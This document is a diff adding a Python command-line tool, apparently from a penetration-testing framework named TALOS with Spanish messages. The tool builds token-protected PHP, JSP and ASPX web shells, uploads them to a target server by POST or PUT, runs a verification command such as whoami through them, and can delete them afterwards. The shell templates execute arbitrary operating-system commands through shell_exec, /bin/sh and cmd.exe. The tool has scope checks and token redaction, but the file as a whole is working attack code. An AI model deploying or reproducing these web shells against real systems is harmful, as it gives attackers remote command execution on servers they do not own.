@@ -1,0 +1,506 @@
+#!/usr/bin/env python3
+"""Generate, upload, verify and optionally remove a one-shot web shell.
+
+The shell is a minimal PHP/JSP/ASPX file protected by a random token. The
+token is stored in a 0600 file and never passed in a URL, argv or log. Upload
+and verification use TALOS evidence helpers; verification requires a
+differential response (correct token vs. wrong token). Use ``--cleanup`` to
+delete the remote file after the check.
+"""
+from __future__ import annotations
+
+import argparse
+import hashlib
+import json
+import os
+import re
+import secrets
+import shlex
+import sys
+from datetime import datetime
+from pathlib import Path
+from urllib.parse import quote, urlencode, urlsplit, urlunsplit
+
+REPO_ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(REPO_ROOT / "tools"))
+from taloslab import http as lab_http  # noqa: E402
+from taloslab import scope as lab_scope  # noqa: E402
+
+TOOL_VERSION = 1
+TOKEN_RE = re.compile(r"^[A-Za-z0-9._~-]{8,}$")
+NAME_RE = re.compile(r"^[A-Za-z0-9._-]+$")
+REMOTE_EXTENSIONS = {
+    "php": {".php", ".phtml"},
+    "jsp": {".jsp"},
+    "aspx": {".aspx"},
+}
+CONTENT_TYPES = {
+    "php": "application/x-httpd-php",
+    "jsp": "application/jsp",
+    "aspx": "application/aspx",
+}
+MARKER = "TALOS:"
+
+
+class WebShellError(RuntimeError):
+    pass
+
+
+def now_iso() -> str:
+    return datetime.now().astimezone().isoformat(timespec="seconds")
+
+
+def positive_int(value: str) -> int:
+    try:
+        number = int(value)
+    except ValueError as exc:
+        raise argparse.ArgumentTypeError("debe ser un entero") from exc
+    if number <= 0:
+        raise argparse.ArgumentTypeError("debe ser > 0")
+    return number
+
+
+def redact(value: object, token: str) -> str:
+    text = "" if value is None else str(value)
+    if token:
+        text = text.replace(token, "***REDACTED***")
+    return text
+
+
+def validate_token(token: str) -> str:
+    value = str(token or "").strip()
+    if not TOKEN_RE.fullmatch(value):
+        raise WebShellError(
+            "token inválido: usar 8+ caracteres [A-Za-z0-9._~-]"
+        )
+    return value
+
+
+def ensure_token_file(path: Path, campaign: Path) -> tuple[str, Path]:
+    target = Path(path)
+    if not target.is_absolute():
+        target = campaign / target
+    if target.exists():
+        if target.is_symlink():
+            raise WebShellError("token-file no puede ser symlink")
+        if not target.is_file():
+            raise WebShellError("token-file no es un fichero regular")
+        try:
+            token = validate_token(target.read_text(encoding="utf-8").splitlines()[0])
+            os.chmod(target, 0o600)
+        except (OSError, IndexError) as exc:
+            raise WebShellError(f"no se pudo leer token-file: {exc}") from exc
+        return token, target
+    token = secrets.token_urlsafe(24)
+    target.parent.mkdir(parents=True, exist_ok=True)
+    try:
+        fd = os.open(
+            str(target),
+            os.O_WRONLY | os.O_CREAT | os.O_EXCL | os.O_NOFOLLOW,
+            0o600,
+        )
+    except OSError as exc:
+        raise WebShellError(f"no se pudo crear token-file: {exc}") from exc
+    try:
+        with os.fdopen(fd, "w", encoding="utf-8") as handle:
+            handle.write(token + "\n")
+    except OSError as exc:
+        raise WebShellError(f"no se pudo escribir token-file: {exc}") from exc
+    os.chmod(target, 0o600)
+    return token, target
+
+
+def render_shell(kind: str, token: str) -> str:
+    token = validate_token(token)
+    if kind == "php":
+        return (
+            "<?php\n"
+            f"$t = '{token}';\n"
+            "if (isset($_REQUEST['t']) && hash_equals($t, (string)$_REQUEST['t'])) {\n"
+            "    if (isset($_REQUEST['d'])) { @unlink(__FILE__); echo 'TALOS:DELETED'; exit; }\n"
+            "    if (isset($_REQUEST['c'])) {\n"
+            "        $o = @shell_exec((string)$_REQUEST['c']);\n"
+            "        echo 'TALOS:' . ($o === null ? '' : $o);\n"
+            "    } else { echo 'TALOS:OK'; }\n"
+            "}\n"
+            "?>\n"
+        )
+    if kind == "jsp":
+        return (
+            '<%@ page import="java.io.*" %><%\n'
+            f'String t = "{token}";\n'
+            'if (t.equals(request.getParameter("t"))) {\n'
+            '  if (request.getParameter("d") != null) {\n'
+            "    new File(application.getRealPath(request.getServletPath())).delete();\n"
+            '    out.print("TALOS:DELETED");\n'
+            '  } else if (request.getParameter("c") != null) {\n'
+            "    Process p = Runtime.getRuntime().exec(new String[]{\"/bin/sh\",\"-c\", request.getParameter(\"c\")});\n"
+            "    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));\n"
+            "    String line;\n"
+            '    while ((line = br.readLine()) != null) out.print("TALOS:" + line + "\\n");\n'
+            '  } else { out.print("TALOS:OK"); }\n'
+            "}\n"
+            "%>\n"
+        )
+    if kind == "aspx":
+        return (
+            '<%@ Page Language="C#" %>\n'
+            "<%\n"
+            f'string t = "{token}";\n'
+            'if (Request["t"] == t) {\n'
+            '  if (Request["d"] != null) {\n'
+            "    System.IO.File.Delete(Server.MapPath(Request.Path));\n"
+            '    Response.Write("TALOS:DELETED");\n'
+            '  } else if (Request["c"] != null) {\n'
+            '    var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c " + Request["c"]);\n'
+            "    psi.RedirectStandardOutput = true; psi.UseShellExecute = false;\n"
+            "    var p = System.Diagnostics.Process.Start(psi);\n"
+            '    Response.Write("TALOS:" + p.StandardOutput.ReadToEnd());\n'
+            '  } else { Response.Write("TALOS:OK"); }\n'
+            "}\n"
+            "%>\n"
+        )
+    raise WebShellError(f"kind no soportado: {kind}")
+
+
+def multipart(field: str, filename: str, content: bytes, content_type: str) -> tuple[bytes, str]:
+    boundary = "----talos" + secrets.token_hex(12)
+    head = (
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="{field}"; filename="{filename}"\r\n'
+        f"Content-Type: {content_type}\r\n\r\n"
+    ).encode("utf-8")
+    tail = f"\r\n--{boundary}--\r\n".encode("utf-8")
+    return head + content + tail, f"multipart/form-data; boundary={boundary}"
+
+
+def derive_upload_url(upload_url: str, method: str, remote_name: str) -> str:
+    if method == "POST":
+        return upload_url
+    parts = urlsplit(upload_url)
+    if parts.path.endswith("/"):
+        return urlunsplit(
+            (
+                parts.scheme,
+                parts.netloc,
+                parts.path + quote(remote_name),
+                parts.query,
+                parts.fragment,
+            )
+        )
+    return upload_url
+
+
+def derive_shell_url(
+    upload_url: str, method: str, remote_name: str, explicit: str | None
+) -> str:
+    if explicit:
+        return explicit
+    if method == "PUT" and not urlsplit(upload_url).path.endswith("/"):
+        return upload_url
+    parts = urlsplit(upload_url)
+    directory = parts.path
+    if not directory.endswith("/"):
+        directory = directory.rsplit("/", 1)[0] + "/"
+    return urlunsplit(
+        (
+            parts.scheme,
+            parts.netloc,
+            directory + quote(remote_name),
+            "",
+            "",
+        )
+    )
+
+
+def parse_headers(values: list[str]) -> dict[str, str]:
+    headers: dict[str, str] = {}
+    for raw in values:
+        if ":" not in raw:
+            raise WebShellError(f"header inválido: {raw}")
+        name, _, value = raw.partition(":")
+        if not name.strip():
+            raise WebShellError(f"header sin nombre: {raw}")
+        headers[name.strip()] = value.strip()
+    return headers
+
+
+def response_record(response: dict) -> dict:
+    return {
+        "status": int(response.get("status", 0) or 0),
+        "bytes": int(response.get("body_bytes", 0) or 0),
+        "sha256": str(response.get("body_sha256", "") or ""),
+        "preview": str(response.get("body", "") or "")[:600],
+        "elapsed_ms": int(response.get("elapsed_ms", 0) or 0),
+        "raw_log": str(response.get("raw_log", "") or ""),
+        "error": str(response.get("error", "") or ""),
+    }
+
+
+def _post_form(
+    url: str,
+    campaign: Path,
+    fields: dict[str, str],
+    timeout: int,
+    tag: str,
+) -> dict:
+    body = urlencode(fields).encode("utf-8")
+    return lab_http.request(
+        "POST",
+        url,
+        campaign=campaign,
+        body=body,
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        timeout=timeout,
+        tag=tag,
+        raw=True,
+        redact_body=True,
+        max_chars=4096,
+    )
+
+
+def webshell_push(
+    kind: str,
+    upload_url: str,
+    field: str,
+    method: str,
+    remote_name: str,
+    token_file: Path,
+    verify_cmd: str,
+    cleanup: bool,
+    headers: dict[str, str],
+    shell_url: str | None,
+    campaign: Path,
+    timeout: int,
+) -> tuple[int, dict]:
+    if not NAME_RE.fullmatch(field):
+        raise WebShellError("field inválido")
+    if not NAME_RE.fullmatch(remote_name):
+        raise WebShellError("remote-name debe ser un nombre simple sin rutas")
+    if Path(remote_name).suffix.lower() not in REMOTE_EXTENSIONS[kind]:
+        raise WebShellError(
+            f"remote-name debe terminar en {sorted(REMOTE_EXTENSIONS[kind])}"
+        )
+    upload_target = derive_upload_url(upload_url, method, remote_name)
+    shell = derive_shell_url(upload_url, method, remote_name, shell_url)
+    for candidate in (upload_url, shell):
+        allowed, reason = lab_scope.check_url(candidate, campaign=campaign, resolve_dns=True)
+        if not allowed:
+            return 4, {
+                "ok": False,
+                "scope_blocked": True,
+                "error": "scope_blocked: " + reason,
+                "url": candidate,
+            }
+    token, token_path = ensure_token_file(token_file, campaign)
+    content = render_shell(kind, token).encode("utf-8")
+    digest = hashlib.sha256(content).hexdigest()
+    request_headers = dict(headers)
+    if method == "POST":
+        body, content_type = multipart(
+            field, remote_name, content, CONTENT_TYPES[kind]
+        )
+        request_headers["Content-Type"] = content_type
+    else:
+        body = content
+        if not any(name.lower() == "content-type" for name in request_headers):
+            request_headers["Content-Type"] = CONTENT_TYPES[kind]
+    upload = lab_http.request(
+        method,
+        upload_target,
+        campaign=campaign,
+        body=body,
+        headers=request_headers,
+        timeout=timeout,
+        tag="webshell-upload",
+        raw=True,
+        redact_body=True,
+        max_chars=4096,
+    )
+    upload_ok = bool(
+        upload.get("ok")
+        and 200 <= int(upload.get("status", 0) or 0) < 400
+    )
+    upload_record = response_record(upload)
+    upload_record["preview"] = redact(upload_record["preview"], token)
+    upload_record["error"] = redact(upload_record["error"], token)
+    result = {
+        "version": TOOL_VERSION,
+        "kind": "talos-webshell-push",
+        "generated_at": now_iso(),
+        "shell_kind": kind,
+        "remote_name": remote_name,
+        "upload_url": upload_target,
+        "shell_url": shell,
+        "method": method,
+        "field": field,
+        "verify_cmd": verify_cmd,
+        "token_file": str(token_path),
+        "shell_sha256": digest,
+        "upload": upload_record,
+        "cleanup_requested": bool(cleanup),
+        "cleanup_command": (
+            f"curl -sS -X POST {shlex.quote(shell)} "
+            f'--data-urlencode "t=$(cat {shlex.quote(str(token_path))})" '
+            "--data 'd=1'"
+        ),
+    }
+    if not upload_ok:
+        result.update(
+            {
+                "ok": False,
+                "uploaded": False,
+                "verified": False,
+                "failure": "upload",
+            }
+        )
+        return 1, result
+
+    wrong = _post_form(
+        shell,
+        campaign,
+        {"t": secrets.token_urlsafe(12), "c": verify_cmd},
+        timeout,
+        "webshell-wrong-token",
+    )
+    correct = _post_form(
+        shell,
+        campaign,
+        {"t": token, "c": verify_cmd},
+        timeout,
+        "webshell-verify",
+    )
+    wrong_text = redact(str(wrong.get("body", "") or ""), token)
+    correct_text = redact(str(correct.get("body", "") or ""), token)
+    wrong_marker = MARKER in wrong_text
+    correct_marker = MARKER in correct_text
+    verified = bool(
+        correct.get("ok")
+        and int(correct.get("status", 0) or 0) == 200
+        and correct_marker
+        and not wrong_marker
+    )
+    wrong_record = response_record(wrong)
+    correct_record = response_record(correct)
+    wrong_record["preview"] = redact(wrong_record["preview"], token)
+    correct_record["preview"] = redact(correct_record["preview"], token)
+    wrong_record["error"] = redact(wrong_record["error"], token)
+    correct_record["error"] = redact(correct_record["error"], token)
+    result["verify"] = {
+        "wrong_token": wrong_record,
+        "correct_token": correct_record,
+        "wrong_marker": wrong_marker,
+        "correct_marker": correct_marker,
+        "verified": verified,
+    }
+    result["uploaded"] = True
+    cleanup_record = None
+    cleanup_ok: bool | None = None
+    if cleanup:
+        delete = _post_form(
+            shell,
+            campaign,
+            {"t": token, "d": "1"},
+            timeout,
+            "webshell-cleanup",
+        )
+        delete_text = redact(str(delete.get("body", "") or ""), token)
+        cleanup_ok = bool(
+            delete.get("ok")
+            and int(delete.get("status", 0) or 0) == 200
+            and "TALOS:DELETED" in delete_text
+        )
+        cleanup_record = response_record(delete)
+        cleanup_record["preview"] = redact(cleanup_record["preview"], token)
+        cleanup_record["error"] = redact(cleanup_record["error"], token)
+    result["cleanup"] = {
+        "requested": bool(cleanup),
+        "ok": cleanup_ok,
+        "response": cleanup_record,
+    }
+    result["verified"] = verified
+    result["ok"] = bool(verified and (cleanup_ok is not False))
+    if not verified:
+        result["failure"] = "verify"
+    elif cleanup_ok is False:
+        result["failure"] = "cleanup"
+    return 0 if result["ok"] else 1, result
+
+
+def build_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(
+        prog="webshell-push",
+        description="Sube, verifica y limpia un web shell mínimo de un solo uso.",
+    )
+    parser.add_argument("--kind", required=True, choices=("php", "jsp", "aspx"))
+    parser.add_argument("--upload-url", required=True)
+    parser.add_argument("--field", default="file")
+    parser.add_argument("--method", choices=("PUT", "POST"), default="POST")
+    parser.add_argument("--remote-name", required=True)
+    parser.add_argument("--token-file", default=None)
+    parser.add_argument("--verify-cmd", default="whoami")
+    parser.add_argument("--cleanup", action="store_true", default=False)
+    parser.add_argument("--header", action="append", default=[])
+    parser.add_argument("--shell-url", default=None)
+    parser.add_argument("--campaign", default=".")
+    parser.add_argument("--out", default=None)
+    parser.add_argument("--timeout", type=positive_int, default=15)
+    return parser
+
+
+def main(argv: list[str] | None = None) -> int:
+    args = build_parser().parse_args(argv)
+    campaign = Path(args.campaign).resolve()
+    stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
+    token_file = Path(args.token_file) if args.token_file else (
+        campaign / "loot" / "secrets" / f"webshell-{stamp}-{secrets.token_hex(2)}.token"
+    )
+    out_path = (
+        Path(args.out)
+        if args.out
+        else campaign / "notes" / f"webshell-push-{stamp}.json"
+    )
+    if not out_path.is_absolute():
+        out_path = campaign / out_path
+    try:
+        headers = parse_headers(args.header)
+        code, result = webshell_push(
+            args.kind,
+            args.upload_url,
+            args.field,
+            args.method,
+            args.remote_name,
+            token_file,
+            args.verify_cmd,
+            args.cleanup,
+            headers,
+            args.shell_url,
+            campaign,
+            args.timeout,
+        )
+    except WebShellError as exc:
+        print(
+            json.dumps({"ok": False, "error": str(exc)}, ensure_ascii=False)
+        )
+        print(f"ERROR: {exc}", file=sys.stderr)
+        return 2
+    out_path.parent.mkdir(parents=True, exist_ok=True)
+    try:
+        out_path.write_text(
+            json.dumps(result, ensure_ascii=False, indent=2) + "\n",
+            encoding="utf-8",
+        )
+    except OSError as exc:
+        print(
+            json.dumps({"ok": False, "error": f"no se pudo escribir {out_path}: {exc}"}, ensure_ascii=False)
+        )
+        print(f"ERROR: no se pudo escribir {out_path}: {exc}", file=sys.stderr)
+        return 2
+    if code == 0 and result.get("cleanup_command"):
+        print(f"cleanup: {result['cleanup_command']}", file=sys.stderr)
+    print(json.dumps(result, ensure_ascii=False, indent=2))
+    return code
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
